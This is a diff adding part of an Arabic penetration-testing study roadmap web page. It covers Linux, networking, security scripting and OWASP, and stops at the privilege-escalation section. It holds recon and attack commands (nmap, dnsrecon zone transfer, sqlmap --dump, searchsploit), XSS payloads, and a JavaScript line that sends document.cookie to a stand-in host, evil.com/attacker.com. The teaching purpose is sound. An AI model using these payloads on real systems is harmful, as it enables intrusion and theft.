@@ -992,4 +992,790 @@ footer {
 <span class="cm"># ═══ find ═══</span><br>
 <span class="p">user@kali:~$ </span><span class="c">find / -name "*.conf" 2>/dev/null</span>   <span class="cm"> # بالاسم</span><br>
 <span class="p">user@kali:~$ </span><span class="c">find / -perm -4000 2>/dev/null</span>      <span class="cm"> # SUID files</span><br>
-<span class="p">user@kali:~$ </span><span class="c">find / -mtime -1 2>/dev/null</span>        <span class
+<span class="p">user@kali:~$ </span><span class="c">find / -mtime -1 2>/dev/null</span>        <span class="cm"> # معدّل اليوم</span><br><br>
+<span class="cm"># ═══ إدارة العمليات ═══</span><br>
+<span class="p">user@kali:~$ </span><span class="c">nmap long_scan &</span>                 <span class="cm"> # تشغيل في الخلفية</span><br>
+<span class="p">user@kali:~$ </span><span class="c">jobs</span>                             <span class="cm"> # عمليات الخلفية</span><br>
+<span class="p">user@kali:~$ </span><span class="c">kill -9 $(pgrep nmap)</span>            <span class="cm"> # إيقاف</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+      </div><!-- /topics p1 -->
+    </div><!-- /phase 1 -->
+
+    <!-- PHASE 2: NETWORKING -->
+    <div class="phase" id="p2">
+      <div class="phase-header">
+        <div class="phase-icon">🌐</div>
+        <div class="phase-meta">
+          <div class="phase-num">PHASE 02 / 04</div>
+          <div class="phase-title" style="color:var(--acid)">أساسيات الشبكات</div>
+          <div class="phase-desc">بدون فهم الشبكات لن تفهم ما تفعله أدوات الاختراق — هذه المرحلة أساسية لفهم كيف تعمل الإنترنت</div>
+        </div>
+        <div class="phase-time">⏱ مدة التعلم<br><strong style="color:var(--acid);font-size:1.2rem">4–6 أسابيع</strong></div>
+      </div>
+
+      <div class="topics">
+        <!-- IP & Subnetting -->
+        <div class="topic" id="t_ip">
+          <div class="topic-header" onclick="toggleTopic('t_ip')">
+            <span class="topic-icon">📍</span>
+            <span class="topic-name">IP Address & Subnetting</span>
+            <span class="topic-badge" style="background:rgba(178,255,89,.06);border:1px solid rgba(178,255,89,.15);color:var(--acid)">أساسي</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">عنوان IP هو "عنوان بيتك" على الشبكة. كل جهاز متصل بالإنترنت أو شبكة محلية له عنوان IP. فهمه ضروري لاستيعاب كل أدوات الفحص والاختراق.</div>
+            <div class="concepts">
+              <div class="concept"><div class="concept-head"><span class="concept-icon">🏠</span><span class="concept-title">IPv4</span></div><div class="concept-desc">4 أرقام (0-255) مفصولة بنقاط: <strong style="color:var(--neon);font-family:monospace">192.168.1.1</strong>. حوالي 4.3 مليار عنوان — وصلت للحد الأقصى ونستخدم IPv6 الآن.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">🏘️</span><span class="concept-title acid">Subnet / CIDR</span></div><div class="concept-desc"><strong style="font-family:monospace;color:var(--acid)">192.168.1.0/24</strong> تعني: الشبكة 192.168.1.0 وفيها 254 جهاز ممكن. الـ /24 يعني 24 بت محجوزة للشبكة.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">🔒</span><span class="concept-title fire">Private vs Public</span></div><div class="concept-desc">Private: 192.168.x.x, 10.x.x.x, 172.16-31.x.x — داخلية محمية. Public: عناوين قابلة للوصول من الإنترنت.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">🔄</span><span class="concept-title gold">NAT</span></div><div class="concept-desc">يحوّل العناوين الداخلية لعنوان خارجي واحد. هذا لماذا شبكتك كلها تظهر بعنوان IP واحد على الإنترنت.</div></div>
+            </div>
+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">IP commands</span><button class="cpbtn" onclick="CP(this,'ip a && ip route && ping -c 4 8.8.8.8')">نسخ</button></div>
+              <div class="term-body">
+<span class="p">user@kali:~$ </span><span class="c">ip a</span>                       <span class="cm"> # كل عناوين الـ IP</span><br>
+<span class="p">user@kali:~$ </span><span class="c">ip route</span>                   <span class="cm"> # جدول التوجيه</span><br>
+<span class="p">user@kali:~$ </span><span class="c">ifconfig</span>                   <span class="cm"> # الطريقة القديمة</span><br>
+<span class="p">user@kali:~$ </span><span class="c">ping -c 4 8.8.8.8</span>         <span class="cm"> # اختبار الاتصال</span><br>
+<span class="p">user@kali:~$ </span><span class="c">curl ifconfig.me</span>           <span class="cm"> # IP العام الخاص بك</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- TCP/IP & Ports -->
+        <div class="topic" id="t_ports">
+          <div class="topic-header" onclick="toggleTopic('t_ports')">
+            <span class="topic-icon">🚪</span>
+            <span class="topic-name">TCP/UDP & Ports — أبواب الاتصال</span>
+            <span class="topic-badge" style="background:rgba(255,107,53,.06);border:1px solid rgba(255,107,53,.15);color:var(--fire)">حرج للأمن</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">المنافذ (Ports) هي "أبواب الاتصال" على كل جهاز. كل خدمة لها منفذ مخصص. فحص المنافذ المفتوحة (Nmap) هو أول خطوة في اختبار الاختراق.</div>
+            <div class="box info"><div class="box-t">💡 TCP vs UDP</div><strong>TCP</strong>: اتصال موثوق — يتأكد من وصول كل بيانات (HTTP, SSH, FTP). <strong>UDP</strong>: اتصال سريع بدون تأكيد — للفيديو والألعاب وDNS.</div>
+            <table class="tbl">
+              <tr><th>المنفذ</th><th>البروتوكول</th><th>الأهمية في الأمن</th></tr>
+              <tr><td class="tc">21</td><td>FTP</td><td>⭐ غالباً يسمح بالدخول Anonymous — أول ما يُفحص</td></tr>
+              <tr><td class="tc">22</td><td>SSH</td><td>⭐ Brute Force، مفاتيح ضعيفة، إعدادات خاطئة</td></tr>
+              <tr><td class="tc">23</td><td>Telnet</td><td>⚠️ بيانات بدون تشفير — خطر جداً</td></tr>
+              <tr><td class="tc">25</td><td>SMTP</td><td>Email relay، Phishing</td></tr>
+              <tr><td class="tc">53</td><td>DNS</td><td>⭐ Zone Transfer، DNS Spoofing</td></tr>
+              <tr><td class="tc">80 / 443</td><td>HTTP / HTTPS</td><td>⭐ Web App vulnerabilities — OWASP Top 10</td></tr>
+              <tr><td class="tc">139 / 445</td><td>SMB</td><td>⭐⭐ EternalBlue، Pass-the-Hash، كثير من الثغرات</td></tr>
+              <tr><td class="tc">3306</td><td>MySQL</td><td>⭐ SQL Injection، كلمات مرور ضعيفة</td></tr>
+              <tr><td class="tc">3389</td><td>RDP</td><td>⭐ BlueKeep، Brute Force على ويندوز</td></tr>
+              <tr><td class="tc">8080</td><td>HTTP-Alt</td><td>لوحات تحكم، APIs، Admin panels</td></tr>
+            </table>
+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">ports & connections</span><button class="cpbtn" onclick="CP(this,'ss -tulnp && lsof -i :80')">نسخ</button></div>
+              <div class="term-body">
+<span class="p">user@kali:~$ </span><span class="c">ss -tulnp</span>             <span class="cm"> # المنافذ المفتوحة على جهازك</span><br>
+<span class="p">user@kali:~$ </span><span class="c">lsof -i :80</span>           <span class="cm"> # من يستخدم المنفذ 80؟</span><br>
+<span class="p">user@kali:~$ </span><span class="c">nc -zv target 22</span>      <span class="cm"> # هل المنفذ 22 مفتوح؟</span><br>
+<span class="p">user@kali:~$ </span><span class="c">netstat -ano</span>          <span class="cm"> # كل الاتصالات</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- DNS -->
+        <div class="topic" id="t_dns">
+          <div class="topic-header" onclick="toggleTopic('t_dns')">
+            <span class="topic-icon">🗂️</span>
+            <span class="topic-name">DNS — دفتر عناوين الإنترنت</span>
+            <span class="topic-badge" style="background:rgba(0,255,224,.06);border:1px solid rgba(0,255,224,.15);color:var(--neon)">مهم</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">DNS يحوّل أسماء المواقع (google.com) لعناوين IP (142.250.x.x). فهمه أساسي للـ Reconnaissance وجمع المعلومات عن الأهداف.</div>
+            <table class="tbl">
+              <tr><th>نوع السجل</th><th>ما يعنيه</th><th>استخدامه في الأمن</th></tr>
+              <tr><td class="tc">A</td><td>اسم نطاق ← IPv4</td><td>أساس كل استطلاع</td></tr>
+              <tr><td class="tc">AAAA</td><td>اسم نطاق ← IPv6</td><td>اكتشاف بنية الشبكة</td></tr>
+              <tr><td class="tc">MX</td><td>خوادم البريد</td><td>هجمات Phishing، Email spoofing</td></tr>
+              <tr><td class="tc">TXT</td><td>نصوص عشوائية</td><td>SPF, DKIM — سياسات الأمان</td></tr>
+              <tr><td class="tc">NS</td><td>خوادم DNS</td><td>Zone Transfer attack</td></tr>
+              <tr><td class="tc">CNAME</td><td>اسم مستعار</td><td>اكتشاف نطاقات فرعية</td></tr>
+            </table>
+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">DNS enumeration</span><button class="cpbtn" onclick="CP(this,'dig google.com ANY && nslookup google.com && dnsrecon -d target.com')">نسخ</button></div>
+              <div class="term-body">
+<span class="p">user@kali:~$ </span><span class="c">dig google.com</span>                   <span class="cm"> # بحث DNS</span><br>
+<span class="p">user@kali:~$ </span><span class="c">dig google.com ANY</span>               <span class="cm"> # كل أنواع السجلات</span><br>
+<span class="p">user@kali:~$ </span><span class="c">dig google.com MX</span>                <span class="cm"> # خوادم البريد</span><br>
+<span class="p">user@kali:~$ </span><span class="c">nslookup target.com</span>              <span class="cm"> # بحث بسيط</span><br>
+<span class="p">user@kali:~$ </span><span class="c">dnsrecon -d target.com</span>           <span class="cm"> # استطلاع DNS</span><br>
+<span class="p">user@kali:~$ </span><span class="c">dnsrecon -d target.com -t axfr</span>   <span class="cm"> # محاولة Zone Transfer</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- OSI Model -->
+        <div class="topic" id="t_osi">
+          <div class="topic-header" onclick="toggleTopic('t_osi')">
+            <span class="topic-icon">🏗️</span>
+            <span class="topic-name">OSI Model — طبقات الشبكة</span>
+            <span class="topic-badge" style="background:rgba(178,255,89,.06);border:1px solid rgba(178,255,89,.15);color:var(--acid)">مفهوم أساسي</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">OSI Model تقسيم نظري لكيفية عمل الشبكات في 7 طبقات. فهمه يساعدك على تحديد في أي طبقة تحدث الهجمات ولماذا تعمل أدوات معينة.</div>
+            <table class="tbl">
+              <tr><th>#</th><th>الطبقة</th><th>ماذا تفعل</th><th>الأدوات / الهجمات</th></tr>
+              <tr><td class="tc">7</td><td>Application</td><td>HTTP, DNS, FTP, SMTP</td><td>XSS, SQLi, Burp Suite</td></tr>
+              <tr><td class="tc">6</td><td>Presentation</td><td>تشفير, ضغط SSL/TLS</td><td>SSL Stripping</td></tr>
+              <tr><td class="tc">5</td><td>Session</td><td>إدارة الجلسات</td><td>Session Hijacking</td></tr>
+              <tr><td class="tc">4</td><td>Transport</td><td>TCP / UDP، المنافذ</td><td>Port Scanning (Nmap)</td></tr>
+              <tr><td class="tc">3</td><td>Network</td><td>IP، التوجيه</td><td>Routing attacks, ICMP</td></tr>
+              <tr><td class="tc">2</td><td>Data Link</td><td>MAC Address، Ethernet</td><td>ARP Spoofing, MITM</td></tr>
+              <tr><td class="tc">1</td><td>Physical</td><td>الأسلاك، الإشارات</td><td>Sniffing (Wireshark)</td></tr>
+            </table>
+            <div class="box tip"><div class="box-t">💡 حيلة للحفظ</div>طبقات OSI من الأعلى: <strong style="color:var(--neon)">A-P-S-T-N-D-P</strong> — "All People Seem To Need Data Processing"</div>
+          </div>
+        </div>
+
+      </div><!-- /topics p2 -->
+    </div><!-- /phase 2 -->
+
+    <!-- PHASE 3: PROGRAMMING -->
+    <div class="phase" id="p3">
+      <div class="phase-header">
+        <div class="phase-icon">💻</div>
+        <div class="phase-meta">
+          <div class="phase-num">PHASE 03 / 04</div>
+          <div class="phase-title" style="color:var(--fire)">البرمجة للأمن</div>
+          <div class="phase-desc">المحترف يصنع أدواته — Python للأتمتة، Bash للسكريبتات، JavaScript لاختبار الويب</div>
+        </div>
+        <div class="phase-time">⏱ مدة التعلم<br><strong style="color:var(--fire);font-size:1.2rem">8–12 أسبوع</strong></div>
+      </div>
+
+      <div class="topics">
+        <!-- Python -->
+        <div class="topic" id="t_py">
+          <div class="topic-header" onclick="toggleTopic('t_py')">
+            <span class="topic-icon">🐍</span>
+            <span class="topic-name">Python — لغة #1 للأمن السيبراني</span>
+            <span class="topic-badge" style="background:rgba(255,107,53,.06);border:1px solid rgba(255,107,53,.15);color:var(--fire)">ضروري</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">Python هي اللغة الأكثر استخداماً في الأمن السيبراني — معظم أدوات الاختراق الحديثة مكتوبة بها (Metasploit modules, SQLmap, Scapy, Impacket). سهلة التعلم وقوية جداً.</div>
+            <div class="subsec-title">⬡ &nbsp;لماذا Python؟</div>
+            <div class="concepts">
+              <div class="concept"><div class="concept-head"><span class="concept-icon">⚡</span><span class="concept-title">الأتمتة</span></div><div class="concept-desc">اكتب سكريبت ينفذ scan لآلاف الأهداف، يفلتر النتائج، ويرسل تقريراً — كل هذا في دقائق.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">🌐</span><span class="concept-title acid">Web Scraping</span></div><div class="concept-desc">جمع معلومات من المواقع تلقائياً باستخدام requests + BeautifulSoup — أساس الـ OSINT.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">🔧</span><span class="concept-title fire">بناء الأدوات</span></div><span class="concept-desc">اكتب Port Scanner، Brute Forcer، Exploit خاصك — هذا ما يميز المحترف الحقيقي.</span></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">📊</span><span class="concept-title gold">تحليل البيانات</span></div><div class="concept-desc">تحليل logs، pcap files، binary data — Python مثالي لأي تحليل جنائي.</div></div>
+            </div>
+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">python_security_basics.py</span><button class="cpbtn" onclick="CP(this,'import socket\nimport subprocess\n\n# Simple Port Scanner\ntarget = input(\"Target: \")\nfor port in range(1, 1025):\n    s = socket.socket()\n    s.settimeout(0.5)\n    if s.connect_ex((target, port)) == 0:\n        print(f\"[OPEN] Port {port}\")\n    s.close()')">نسخ</button></div>
+              <div class="term-body">
+<span class="cm"># ═══ الأساسيات ═══</span><br>
+<span class="hv">import</span> <span class="c">socket, subprocess, os, sys</span><br>
+<span class="hv">from</span> <span class="c">datetime import datetime</span><br><br>
+<span class="cm"># المتغيرات والطباعة</span><br>
+<span class="c">target = input(</span><span class="ha">"Target IP: "</span><span class="c">)</span><br>
+<span class="c">print(</span><span class="ha">f"Scanning: {target} at {datetime.now()}"</span><span class="c">)</span><br><br>
+<span class="cm"># Port Scanner بسيط</span><br>
+<span class="hv">for</span> <span class="c">port in range(1, 1025):</span><br>
+<span class="c">    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)</span><br>
+<span class="c">    s.settimeout(</span><span class="ha">0.5</span><span class="c">)</span><br>
+<span class="hv">    if</span> <span class="c">s.connect_ex((target, port)) == 0:</span><br>
+<span class="c">        print(</span><span class="ha">f"[OPEN] Port {port}"</span><span class="c">)</span><br>
+<span class="c">    s.close()</span><br><br>
+<span class="cm"># Web Request</span><br>
+<span class="hv">import</span> <span class="c">requests</span><br>
+<span class="c">r = requests.get(</span><span class="ha">"http://target.com"</span><span class="c">)</span><br>
+<span class="c">print(r.status_code, r.headers[</span><span class="ha">'Server'</span><span class="c">])</span><br><br>
+<span class="cm"># تنفيذ أوامر النظام</span><br>
+<span class="c">result = subprocess.run([</span><span class="ha">'nmap', '-sV', target</span><span class="c">], capture_output=True, text=True)</span><br>
+<span class="c">print(result.stdout)</span>
+              </div>
+            </div>
+            <div class="box tip"><div class="box-t">🗺️ مسار تعلم Python</div>1. Variables & Data Types → 2. Conditionals & Loops → 3. Functions → 4. Files & I/O → 5. Modules → 6. OOP → 7. Sockets → 8. Requests → 9. Scapy</div>
+          </div>
+        </div>
+
+        <!-- Bash -->
+        <div class="topic" id="t_bash">
+          <div class="topic-header" onclick="toggleTopic('t_bash')">
+            <span class="topic-icon">📜</span>
+            <span class="topic-name">Bash Scripting — أتمتة Linux</span>
+            <span class="topic-badge" style="background:rgba(0,255,224,.06);border:1px solid rgba(0,255,224,.15);color:var(--neon)">ضروري</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">Bash Scripting هو "الغراء" الذي يربط أدوات Linux ببعضها. بدلاً من تشغيل 20 أمر يدوياً، اكتب سكريبت يفعل كل شيء تلقائياً.</div>
+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">scan_automation.sh</span><button class="cpbtn" onclick="CP(this,'#!/bin/bash\n\nTARGET=$1\nOUTDIR=\"scan_$(date +%Y%m%d_%H%M)\"\nmkdir -p \"$OUTDIR\"\n\necho \"[*] Scanning: $TARGET\"\nnmap -sC -sV -p- --min-rate 5000 \"$TARGET\" -oN \"$OUTDIR/nmap.txt\"\necho \"[+] Done! Results: $OUTDIR/\"')">نسخ</button></div>
+              <div class="term-body">
+<span class="hl">#!/bin/bash</span>  <span class="cm">← السطر الأول الإجباري</span><br><br>
+<span class="cm"># ═══ المتغيرات والمدخلات ═══</span><br>
+<span class="c">TARGET=$1</span>                    <span class="cm"> # أول argument</span><br>
+<span class="c">OUTDIR="scan_$(date +%Y%m%d)"</span><span class="cm"> # مجلد بالتاريخ</span><br>
+<span class="c">read -p "Enter target: " TARGET</span> <span class="cm"> # إدخال تفاعلي</span><br><br>
+<span class="cm"># ═══ If/Else ═══</span><br>
+<span class="hl">if</span> <span class="c">[ -z "$TARGET" ]; then</span><br>
+<span class="c">    echo "Usage: $0 &lt;target&gt;"</span><br>
+<span class="c">    exit 1</span><br>
+<span class="hl">fi</span><br><br>
+<span class="cm"># ═══ For Loop ═══</span><br>
+<span class="hl">for</span> <span class="c">ip in 192.168.1.{1..254}; do</span><br>
+<span class="c">    ping -c1 -W1 "$ip" &>/dev/null && echo "[UP] $ip"</span><br>
+<span class="hl">done</span><br><br>
+<span class="cm"># ═══ While — قراءة ملف ═══</span><br>
+<span class="hl">while</span> <span class="c">IFS= read -r line; do</span><br>
+<span class="c">    nmap -sV "$line" -oN "scan_${line}.txt"</span><br>
+<span class="hl">done</span> <span class="c">&lt; targets.txt</span><br><br>
+<span class="cm"># ═══ Function ═══</span><br>
+<span class="hl">function</span> <span class="c">full_scan() {</span><br>
+<span class="c">    local t="$1"</span><br>
+<span class="c">    echo "[*] Starting: $t"</span><br>
+<span class="c">    nmap -sC -sV -p- "$t" -oA "results_$t"</span><br>
+<span class="c">}</span><br>
+<span class="c">full_scan "$TARGET"</span><br><br>
+<span class="cm"># التشغيل</span><br>
+<span class="p">user@kali:~$ </span><span class="c">chmod +x scan.sh && ./scan.sh 192.168.1.1</span><br>
+<span class="p">user@kali:~$ </span><span class="c">bash -x scan.sh</span>  <span class="cm"> # debug mode</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- JS/Web -->
+        <div class="topic" id="t_js">
+          <div class="topic-header" onclick="toggleTopic('t_js')">
+            <span class="topic-icon">🌐</span>
+            <span class="topic-name">JavaScript — اختبار ثغرات الويب</span>
+            <span class="topic-badge" style="background:rgba(255,214,0,.06);border:1px solid rgba(255,214,0,.15);color:var(--gold)">مهم للويب</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">JavaScript ضرورية لاختبار ثغرات الويب — خصوصاً XSS وCSRF وDOM Manipulation. بدون فهم JS لن تستطيع فهم كيف تعمل هذه الثغرات.</div>
+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">javascript_security.js</span><button class="cpbtn" onclick="CP(this,'// XSS Cookie Stealing\nfetch(\"http://attacker.com/?c=\"+document.cookie);\n// DOM XSS\ndocument.write(location.hash.slice(1));\n// CSRF\nfetch(\"/admin/delete\", {method:\"POST\"});')">نسخ</button></div>
+              <div class="term-body">
+<span class="cm">// ═══ لماذا JS مهمة للأمن؟ ═══</span><br><br>
+<span class="cm">// 1. فهم XSS (Cross-Site Scripting)</span><br>
+<span class="hy">&lt;script&gt;</span><span class="c">alert(document.cookie)</span><span class="hy">&lt;/script&gt;</span><br>
+<span class="c">fetch(</span><span class="ha">"http://evil.com/steal?c="</span><span class="c">+document.cookie)</span><br><br>
+<span class="cm">// 2. فهم كيف تعمل مواقع الويب</span><br>
+<span class="c">fetch(</span><span class="ha">'/api/users'</span><span class="c">).then(r => r.json()).then(console.log)</span><br><br>
+<span class="cm">// 3. تحليل الكود في Burp Suite / DevTools</span><br>
+<span class="cm">// كل ما يحدث في المتصفح هو JS</span><br><br>
+<span class="cm">// 4. فهم CSRF</span><br>
+<span class="hv">const</span> <span class="c">form = document.createElement(</span><span class="ha">'form'</span><span class="c">);</span><br>
+<span class="c">form.action = </span><span class="ha">'/transfer'</span><span class="c">;</span><br>
+<span class="c">form.method = </span><span class="ha">'POST'</span><span class="c">;</span>
+              </div>
+            </div>
+            <div class="box info"><div class="box-t">🎯 ركّز على هذه المواضيع في JS</div>DOM Manipulation · fetch/XMLHttpRequest · Event Handlers · Cookies/LocalStorage · JSON · Regular Expressions</div>
+          </div>
+        </div>
+
+      </div><!-- /topics p3 -->
+    </div><!-- /phase 3 -->
+
+    <!-- PHASE 4: SECURITY -->
+    <div class="phase" id="p4">
+      <div class="phase-header">
+        <div class="phase-icon">🔐</div>
+        <div class="phase-meta">
+          <div class="phase-num">PHASE 04 / 04</div>
+          <div class="phase-title" style="color:var(--gold)">أمن المعلومات</div>
+          <div class="phase-desc">الثغرات، الاستغلال، Web Security، OWASP Top 10 — التطبيق الحقيقي لكل ما تعلمته</div>
+        </div>
+        <div class="phase-time">⏱ مدة التعلم<br><strong style="color:var(--gold);font-size:1.2rem">مستمر للأبد</strong></div>
+      </div>
+
+      <div class="topics">
+        <!-- Vulnerabilities -->
+        <div class="topic" id="t_vuln">
+          <div class="topic-header" onclick="toggleTopic('t_vuln')">
+            <span class="topic-icon">🎯</span>
+            <span class="topic-name">Vulnerabilities & Exploits — المفاهيم الجوهرية</span>
+            <span class="topic-badge" style="background:rgba(255,214,0,.06);border:1px solid rgba(255,214,0,.15);color:var(--gold)">أساسي</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">الثغرة (Vulnerability) هي خطأ في الكود أو الإعداد يمكن استغلاله. الـ Exploit هو الأداة أو الكود الذي يستغل هذه الثغرة. فهم الفرق بين الاثنين أساسي.</div>
+            <div class="concepts">
+              <div class="concept"><div class="concept-head"><span class="concept-icon">🐛</span><span class="concept-title">Vulnerability</span></div><div class="concept-desc">خطأ في الكود البرمجي أو إعداد النظام. مثال: كلمة مرور افتراضية، buffer overflow، SQL Injection في كود PHP.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">💥</span><span class="concept-title fire">Exploit</span></div><div class="concept-desc">الكود أو التقنية التي تستغل الثغرة. قد يكون سكريبت Python، أمر في Metasploit، أو طلب HTTP معدّل.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">📦</span><span class="concept-title acid">Payload</span></div><div class="concept-desc">الكود الذي يُنفَّذ بعد الاستغلال. مثال: Reverse Shell يعطيك تحكماً في الجهاز عن بعد.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">0️⃣</span><span class="concept-title gold">Zero-Day</span></div><div class="concept-desc">ثغرة غير معروفة للمطور بعد — أخطر نوع لأنه لا يوجد لها patch. تباع بملايين الدولارات.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">🔢</span><span class="concept-title violet">CVE</span></div><div class="concept-desc">Common Vulnerabilities and Exposures — رقم فريد لكل ثغرة معروفة. مثال: CVE-2021-44228 هو Log4Shell.</div></div>
+              <div class="concept"><div class="concept-head"><span class="concept-icon">⭐</span><span class="concept-title ice">CVSS Score</span></div><div class="concept-desc">نقاط من 0-10 تقيّم خطورة الثغرة. 9-10 = Critical. تستخدمها لتحديد الأولويات.</div></div>
+            </div>
+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">vulnerability research</span><button class="cpbtn" onclick="CP(this,'searchsploit apache 2.4 && searchsploit --cve CVE-2021-41773')">نسخ</button></div>
+              <div class="term-body">
+<span class="cm"># البحث عن ثغرات لخدمة معينة</span><br>
+<span class="p">user@kali:~$ </span><span class="c">searchsploit apache 2.4</span>             <span class="cm"> # ExploitDB محلي</span><br>
+<span class="p">user@kali:~$ </span><span class="c">searchsploit --cve CVE-2021-41773</span>   <span class="cm"> # بالـ CVE</span><br>
+<span class="p">user@kali:~$ </span><span class="c">searchsploit -m 49757</span>               <span class="cm"> # نسخ الـ exploit</span><br>
+<span class="p">user@kali:~$ </span><span class="c">searchsploit --update</span>               <span class="cm"> # تحديث القاعدة</span><br><br>
+<span class="cm"># ربط نتائج Nmap بالثغرات تلقائياً</span><br>
+<span class="p">user@kali:~$ </span><span class="c">nmap -sV target -oX nmap.xml</span><br>
+<span class="p">user@kali:~$ </span><span class="c">searchsploit --nmap nmap.xml</span>        <span class="cm"> # ثغرات كل خدمة!</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- OWASP Top 10 -->
+        <div class="topic" id="t_owasp">
+          <div class="topic-header" onclick="toggleTopic('t_owasp')">
+            <span class="topic-icon">🌐</span>
+            <span class="topic-name">OWASP Top 10 — أخطر ثغرات الويب</span>
+            <span class="topic-badge" style="background:rgba(255,107,53,.06);border:1px solid rgba(255,107,53,.15);color:var(--fire)">ضروري للويب</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">OWASP Top 10 قائمة أخطر 10 ثغرات في تطبيقات الويب تُحدَّث كل بضع سنوات. معرفتها شرط أساسي لأي مختبر اختراق ويب.</div>
+            <table class="tbl">
+              <tr><th>#</th><th>الثغرة</th><th>مثال الهجوم</th><th>الأداة</th></tr>
+              <tr><td class="tc">A01</td><td>Broken Access Control</td><td>تعديل ID في URL للوصول لبيانات غيرك</td><td>Burp Suite</td></tr>
+              <tr><td class="tc">A02</td><td>Cryptographic Failures</td><td>كلمات مرور بدون hashing، HTTP بدون HTTPS</td><td>Wireshark</td></tr>
+              <tr><td class="tc">A03</td><td>💉 Injection (SQLi, XSS)</td><td><code style="font-family:monospace;color:var(--gold)">' OR '1'='1</code> في حقل Login</td><td>SQLmap, Burp</td></tr>
+              <tr><td class="tc">A04</td><td>Insecure Design</td><td>استعادة كلمة مرور بمعلومات شخصية</td><td>Manual Testing</td></tr>
+              <tr><td class="tc">A05</td><td>Security Misconfiguration</td><td>Default credentials، Directory listing مفعّل</td><td>Nikto, Gobuster</td></tr>
+              <tr><td class="tc">A06</td><td>Vulnerable Components</td><td>مكتبة قديمة بها ثغرة معروفة</td><td>OWASP DC</td></tr>
+              <tr><td class="tc">A07</td><td>Auth Failures</td><td>Brute Force، Session Fixation</td><td>Hydra, Burp</td></tr>
+              <tr><td class="tc">A08</td><td>Software & Data Integrity</td><td>CI/CD pipeline مخترق</td><td>SCA Tools</td></tr>
+              <tr><td class="tc">A09</td><td>Security Logging Failures</td><td>لا يوجد سجل للدخول الفاشل</td><td>Log Analysis</td></tr>
+              <tr><td class="tc">A10</td><td>🌐 SSRF</td><td>الخادم يطلب http://169.254.169.254 (AWS Metadata)</td><td>Burp Suite</td></tr>
+            </table>
+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">web vulnerability testing</span><button class="cpbtn" onclick="CP(this,\"sqlmap -u 'http://site/?id=1' --dbs && gobuster dir -u http://site -w /usr/share/wordlists/dirb/common.txt\")">نسخ</button></div>
+              <div class="term-body">
+<span class="cm"># SQL Injection - SQLmap</span><br>
+<span class="p">user@kali:~$ </span><span class="c">sqlmap -u </span><span class="ha">"http://site.com/?id=1"</span><span class="c"> --dbs</span><br>
+<span class="p">user@kali:~$ </span><span class="c">sqlmap -u </span><span class="ha">"http://site.com/?id=1"</span><span class="c"> -D dbname -T users --dump</span><br><br>
+<span class="cm"># Web Enumeration</span><br>
+<span class="p">user@kali:~$ </span><span class="c">gobuster dir -u http://target.com -w /usr/share/wordlists/dirb/common.txt -x php,html</span><br>
+<span class="p">user@kali:~$ </span><span class="c">nikto -h http://target.com</span><br><br>
+<span class="cm"># XSS Payloads أساسية للاختبار</span><br>
+<span class="hy">&lt;script&gt;alert(1)&lt;/script&gt;</span><br>
+<span class="hy">&lt;img src=x onerror=alert(document.cookie)&gt;</span><br>
+<span class="hy">"&gt;&lt;script&gt;alert(document.domain)&lt;/script&gt;</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Privilege Escalation -->
+        <div class="topic" id="t_priv">
+          <div class="topic-header" onclick="toggleTopic('t_priv')">
+            <span class="topic-icon">⬆️</span>
+            <span class="topic-name">Privilege Escalation — رفع الصلاحيات</span>
+            <span class="topic-badge" style="background:rgba(255,214,0,.06);border:1px solid rgba(255,214,0,.15);color:var(--gold)">متقدم</span>
+            <span class="topic-toggle">›</span>
+          </div>
+          <div class="topic-body">
+            <div class="t-intro">بعد الاختراق الأولي، غالباً تكون مستخدماً عادياً. PrivEsc هو رفع صلاحياتك لـ root/SYSTEM. هذه المرحلة تحتاج فهماً عميقاً للنظام.</div>
